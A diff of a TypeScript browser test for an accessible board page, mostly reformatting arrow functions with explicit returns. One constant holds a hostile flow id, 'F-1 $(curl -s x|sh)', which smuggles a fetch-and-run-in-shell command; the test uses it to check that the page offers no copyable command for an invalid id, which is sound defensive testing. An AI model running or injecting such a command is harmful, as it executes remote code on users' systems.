@@ -6,7 +6,9 @@ import { sampleData } from './sample-data.helper.ts';
 
 const hasBrowser = await BrowserPage.available();
 
-afterAll(() => BrowserPage.close());
+afterAll(() => {
+  return BrowserPage.close();
+});
 
 const data = sampleData({ base: Date.now() - 100 * 60_000 });
 const HOSTILE = 'F-1 $(curl -s x|sh)';
@@ -18,9 +20,9 @@ const run = async <TResult>(opts: {
   storage?: Record<string, string>;
 }): Promise<TResult> => {
   const sets = Object.entries(opts.storage ?? {})
-    .map(
-      ([name, value]) => `localStorage.setItem(${JSON.stringify(name)},${JSON.stringify(value)});`,
-    )
+    .map(([name, value]) => {
+      return `localStorage.setItem(${JSON.stringify(name)},${JSON.stringify(value)});`;
+    })
     .join('');
   const raw = await BrowserPage.measure<string>({
     html: BoardTestPage.html({ data: opts.page ?? data }).replace(
@@ -147,11 +149,17 @@ describe.skipIf(!hasBrowser)('the board page for keyboard and screen reader user
   });
 
   test('a flow whose id is not a flow id offers no command to copy; a flow id offers its four', async () => {
-    const first = data.flows.find((flow) => flow.state === 'doing');
-    const ask = data.flows.find((flow) => flow.state === 'ask');
+    const first = data.flows.find((flow) => {
+      return flow.state === 'doing';
+    });
+    const ask = data.flows.find((flow) => {
+      return flow.state === 'ask';
+    });
     const page: IBoardData = {
       ...data,
-      flows: data.flows.map((flow) => (flow === first ? { ...flow, id: HOSTILE } : flow)),
+      flows: data.flows.map((flow) => {
+        return flow === first ? { ...flow, id: HOSTILE } : flow;
+      }),
     };
     const result = await run<{ hostile: number; fine: number }>({
       page,
